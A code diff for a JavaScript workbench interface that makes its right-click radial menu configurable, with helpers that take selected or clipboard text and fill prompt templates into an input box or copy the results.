+      { label: "复制代码块", icon: "code", desc: "把选中 / 剪贴板内容包装为代码块引用" },
+      { label: "自检状态", icon: "refresh", desc: "调用 /shenghao/selfcheck 显示内核状态" },
+      { label: "命令面板", icon: "command", desc: "打开生蚝界面中心命令面板" },
+      { label: "切换主题", icon: "sun", desc: "深色 / 浅色模式切换" },
+      { label: "清空历史", icon: "history", desc: "清空工作台操作历史" },
+      { label: "分享配置", icon: "share", desc: "复制并下载配置 JSON" },
+      { label: "取消", icon: "close", desc: "红色取消扇区（松开无操作）" }
+    ];
+
+    // ---- 选中文本收集：优先页面选区，未选中时回退剪贴板 ----
+    function shGetSelectedText() {
+      try { var sel = window.getSelection ? window.getSelection() : null; return sel ? String(sel.toString() || "").trim() : ""; } catch (e) { return ""; }
+    }
+    function shCollectTextSmart(cb) {
+      var sel = shGetSelectedText();
+      if (sel) { cb(sel, "selection"); return; }
+      try {
+        if (navigator.clipboard && typeof navigator.clipboard.readText === "function") {
+          navigator.clipboard.readText().then(function (t) { cb(String(t || "").trim(), "clipboard"); }).catch(function () { cb("", "none"); });
+          return;
+        }
+      } catch (e) {}
+      cb("", "none");
+    }
+    function shWithSelectedText(cb) {
+      shCollectTextSmart(function (text, from) {
+        if (!text) { shNotify("请先在页面选中要处理的文本，再右键出轮盘", "warn", 2800); return; }
+        try { cb(text); } catch (e) { shNotify("轮盘工具执行失败：" + String((e && e.message) || e), "err", 3200); }
+      });
+    }
+    function shRadialRunActionId(actionId) {
+      var a = SH_RADIAL_ACTIONS[actionId];
+      if (!a) return;
+      if (a.kind === "prompt" || a.kind === "fill") {
+        shCollectTextSmart(function (text, from) {
+          try {
+            if (!text) { shNotify("先选中要处理的文本，" + a.label + " 会自动带上", "warn", 2600); return; }
+            var out = a.kind === "prompt"
+              ? (/\{sel\}|\{选中\}/.test(a.tpl || "") ? String(a.tpl || "").replace(/\{sel\}|\{选中\}/g, text) : (String(a.tpl || "") + "\n\n" + text))
+              : String(a.fn(text) || "");
+            if (!out.trim()) { shNotify("未识别到可处理内容", "warn", 2400); return; }
+            if (fillComposerInput(out)) { shNotify("已填入「" + a.label + "」提示词", "ok", 2200); shLog("轮盘 · " + a.label, "提示词已填入输入框"); }
+            else { shCopyText(out, "输入框不可用，已复制「" + a.label + "」提示词"); }
+          } catch (e) { shNotify(a.label + " 失败：" + String((e && e.message) || e), "err", 3200); }
+        });
+        return;
+      }
+      shWithSelectedText(function (text) {
+        try {
+          var res = a.fn(text);
+          if (res && typeof res.then === "function") {
+            res.then(function (r) {
+              if (r) { shCopyText(r, "「" + a.label + "」结果已复制"); shLog("轮盘 · " + a.label, "已复制结果 " + String(r).length + " 字符"); }
+              else shNotify("「" + a.label + "」没有提取到内容（检查选中文本）", "warn", 2600);
+            }).catch(function (e) { shNotify("「" + a.label + "」失败：" + String((e && e.message) || e), "err", 3200); });
+          } else if (res) {
+            shCopyText(res, "「" + a.label + "」结果已复制");
+            shLog("轮盘 · " + a.label, "已复制结果 " + String(res).length + " 字符");
+          } else {
+            shNotify("「" + a.label + "」没有提取到内容（检查选中文本）", "warn", 2600);
+          }
+        } catch (e) { shNotify("「" + a.label + "」失败：" + String((e && e.message) || e), "err", 3200); }
+      });
+    }
+    function shRadialPromptSector(tpl, label) {
+      var raw = String(tpl || "");
+      var needsSel = /\{sel\}|\{选中\}/.test(raw);
+      var fill = function (text) {
+        var out = needsSel ? raw.replace(/\{sel\}|\{选中\}/g, text || "") : (raw ? (text ? raw + "\n\n" + text : raw) : (text || ""));
+        if (!out.trim()) { shNotify("提示词为空", "warn", 2200); return; }
+        if (fillComposerInput(out)) { shNotify("已填入提示词扇区", "ok", 2200); shLog("轮盘 · " + (label || "自定义提示词"), "已填入"); }
+        else shCopyText(out, "输入框不可用，已复制提示词到剪贴板");
+      };
+      if (!needsSel) { fill(shGetSelectedText()); return; }
+      shWithSelectedText(fill);
+    }
+
+    // ---- 轮盘配置 ↔ 可编译扇区 ----
+    function shRadialDefaultConfig() {
+      return [
+        { type: "builtin", label: "撤回重编" },
+        { type: "builtin", label: "复制选中" },
+        { type: "action", action: "ioc_extract" },
+        { type: "action", action: "smart_decode" },
+        { type: "action", action: "recon_cmd" },
+        { type: "action", action: "prompt_reverse" },
+        { type: "action", action: "hash_fingerprint" },
+        { type: "builtin", label: "命令面板" },
+        { type: "action", action: "cancel" }
+      ];
+    }
+    function shRadialConfigGet() {
+      var s = shLoadSettings();
+      if (Array.isArray(s.radialItems) && s.radialItems.length) {
+        try { return JSON.parse(JSON.stringify(s.radialItems)); } catch (e) { return shRadialDefaultConfig(); }
+      }
+      return shRadialDefaultConfig();
+    }
+    function shRadialConfigSave(list) {
+      var s = shLoadSettings();
+      s.radialItems = (Array.isArray(list) && list.length) ? list : null;
+      shSaveSettings(s);
+    }
+    function shRadialCompile(list) {
+      var out = [];
+      list = Array.isArray(list) ? list : [];
+      for (var i = 0; i < list.length; i++) {
+        var c = list[i] || {};
+        if (c.type === "prompt") {
+          var plabel = c.label || ("提示词" + (i + 1));
+          (function (p, lb, ic) {
+            out.push({ icon: ic || "template", label: lb, type: "prompt", fn: function () { shRadialPromptSector(p, lb); } });
+          })(String(c.prompt || ""), plabel, c.icon);
+          continue;
+        }
+        if (c.action === "cancel") { out.push({ icon: c.icon || "close", label: c.label || "取消", type: "cancel", fn: null }); continue; }
+        if (c.action && SH_RADIAL_ACTIONS[c.action]) {
+          var aid = c.action;
+          out.push({
+            icon: c.icon || SH_RADIAL_ACTIONS[aid].icon,
+            label: c.label || SH_RADIAL_ACTIONS[aid].label,
+            type: (SH_RADIAL_ACTIONS[aid].kind === "copy") ? "action" : "prompt",
+            action: aid,
+            fn: (function (id) { return function () { shRadialRunActionId(id); }; })(aid)
+          });
+          continue;
+        }
+        var lbl = c.label || ("项" + (i + 1));
+        if (lbl === "取消") { out.push({ icon: c.icon || "close", label: "取消", type: "cancel", fn: null }); continue; }
+        var f = SH_RADIAL_BUILTINS[lbl];
+        out.push({ icon: c.icon || "sparkles", label: lbl, type: "builtin", fn: (f === undefined ? null : f) });
+      }
+      if (!out.length) return shRadialCompile(shRadialDefaultConfig());
+      return out;
+    }
+    function shRadialDefaultItems() { return shRadialCompile(shRadialDefaultConfig()); }
     function shRadialItems() {
       var s = shLoadSettings();
-      // 9 扇区：8 功能 + 1 专门「取消」扇区（正下方）
-      return [
-        { icon: "undo", label: "撤回重编", fn: function () { shRadialDoRewind(); } },
-        { icon: "refresh", label: "自检状态", fn: function () { shRadialDoSelfcheck(); } },
-        { icon: "code", label: "复制代码块", fn: shCopySelectionAsCode },
-        { icon: "copy", label: "复制选中", fn: function () { try { var t = ""; var sel = window.getSelection(); t = sel ? sel.toString() : ""; if (t) { shCopyText(t, "已复制"); } else { shNotify("未选中文本", "warn"); } } catch (e) {} } },
-        { icon: "close", label: "取消", fn: null },   // 专门取消扇区（正下方）
-        { icon: "command", label: "命令面板", fn: function () { shOpenWorkspace("home"); var i = document.getElementById("shenghao-cmd-input"); if (i) setTimeout(function () { i.focus(); }, 60); } },
-        { icon: s.dark ? "sun" : "moon", label: s.dark ? "浅色" : "深色", fn: function () { shToggleDark(); } },
-        { icon: "history", label: "清空历史", fn: function () { shClearHistory(); shNotify("历史记录已清空", "ok"); } },
-        { icon: "share", label: "分享配置", fn: shShareConfig }
-      ];
+      if (!Array.isArray(s.radialItems) || s.radialItems.length === 0) return shRadialDefaultItems();
+      var compiled = shRadialCompile(s.radialItems);
+      return compiled.length ? compiled : shRadialDefaultItems();
     }
 
     // 撤回重编：复用 requestRewind + fillComposerInput（无 props 时从 URL 解析 sessionId）
@@ -3800,7 +4816,7 @@ window.__ModuleLoader__.load({
         var tr = (SH_RADIAL_R_INNER + SH_RADIAL_R_OUTER) / 2;
         var tx = cx + tr * Math.cos(am * Math.PI / 180);
         var ty = cy + tr * Math.sin(am * Math.PI / 180);
-        el("text", { x: tx, y: ty - 2, "text-anchor": "middle", "font-size": 12.5, "font-weight": 700, fill: txtFill, "font-family": "var(--sh-font)" }, "sh-radial-txt").textContent = st.items[i].label;
+        el("text", { x: tx, y: ty - 2, "text-anchor": "middle", "font-size": (n > 9 ? 11 : 12.5), "font-weight": 700, fill: txtFill, "font-family": "var(--sh-font)" }, "sh-radial-txt").textContent = st.items[i].label;
       }
       // 中心圆（不透明）+ 当前悬停项名（无悬停时空白）
       el("circle", { cx: cx, cy: cy, r: SH_RADIAL_R_INNER, fill: "var(--sh-surface)", stroke: "var(--sh-border-strong)", "stroke-width": 1 });
